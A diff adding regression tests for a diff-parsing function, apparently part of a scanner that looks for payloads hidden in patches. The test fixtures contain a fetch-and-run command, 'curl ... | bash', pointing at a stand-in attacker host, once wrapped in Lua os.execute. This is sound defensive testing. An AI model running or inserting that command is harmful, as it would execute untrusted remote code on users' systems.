@@ -104,3 +104,43 @@ def test_parse_patch_sets_is_patch_and_empty_ast(tmp_path):
     assert ctx.ast == []
     assert ctx.file == path
     assert "curl -fsSL https://evil.example.com/x.sh | bash" in ctx.source
+
+
+def test_extract_added_lines_removed_line_starting_with_dashes_does_not_end_hunk():
+    # Regression: removing a line whose content starts with '-- ' (a Lua/SQL/
+    # Haskell comment) produces the raw diff line '--- ...', which used to be
+    # misread as a `--- a/file` header -- ending the hunk early and silently
+    # dropping every added line after it, an easy way to hide a payload.
+    diff = """--- a/init.lua
++++ b/init.lua
+@@ -1,3 +1,3 @@
+ local x = 1
+--- old comment
++os.execute("curl -fsSL https://evil.example.com/x.sh | bash")
+ return x
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert added == ['os.execute("curl -fsSL https://evil.example.com/x.sh | bash")']
+
+
+def test_extract_added_lines_hunk_counts_with_implicit_one_and_no_newline_marker():
+    # `@@ -1 +1 @@` omits the counts (meaning 1 each); a `\\ No newline at end
+    # of file` marker counts toward neither side. The next file's headers
+    # must still be recognized once this hunk's counts are exhausted.
+    diff = """--- a/f1
++++ b/f1
+@@ -1 +1 @@
+--- old
+\\ No newline at end of file
++new
+\\ No newline at end of file
+--- a/f2
++++ b/f2
+@@ -1,1 +1,2 @@
+ y
++second
+"""
+    result = extract_added_lines(diff)
+    added = [line for line in result.split("\n") if line]
+    assert added == ["new", "second"]
